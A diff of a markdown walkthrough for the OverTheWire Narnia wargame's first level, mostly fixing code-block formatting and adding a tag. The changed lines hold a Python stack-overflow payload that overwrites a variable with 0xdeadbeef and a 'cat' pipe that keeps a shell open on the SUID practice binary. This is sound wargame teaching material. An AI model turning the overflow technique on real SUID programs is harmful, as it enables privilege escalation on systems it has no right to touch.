@@ -7,7 +7,7 @@ category: "Pwn"
 series: "narnia"
 seriesOrder: 1
 difficulty: "Intermediate"
-tags: ["overthewire", "pwn", "buffer-overflow", "suid"]
+tags: ["overthewire", "pwn", "buffer-overflow", "suid", "ssh"]
 officialUrl: "https://overthewire.org/wargames/narnia/narnia1.html"
 comments: true
 readingTime: 2
@@ -71,21 +71,15 @@ Further reading:
 
    Send 20 `A` (fill `buf`) + 4 `B` (overwrite `val`) + newline:
 
-   ```bash
-   python3 - <<'PY' | ./narnia0
-   ```
-
+```bash
+python3 - <<'PY' | ./narnia0
 import sys
-sys.stdout.buffer.write(b"A"\*20 + b"BBBB" + b"\n")
+sys.stdout.buffer.write(b"A"*20 + b"BBBB" + b"\n")
 PY
-
 # ...
-
 # val: 0x42424242
-
 # WAY OFF!!!!
-
-````
+```
 
 *Why?* `BBBB` is `0x42`×4 → `0x42424242`. Seeing that value proves the overwrite.
 
@@ -102,7 +96,7 @@ import sys
 sys.stdout.buffer.write(b"A"*20 + b"\xef\xbe\xad\xde" + b"\n")
 PY
 cat ) | ./narnia0
-````
+```
 
 Expected lines include:
 
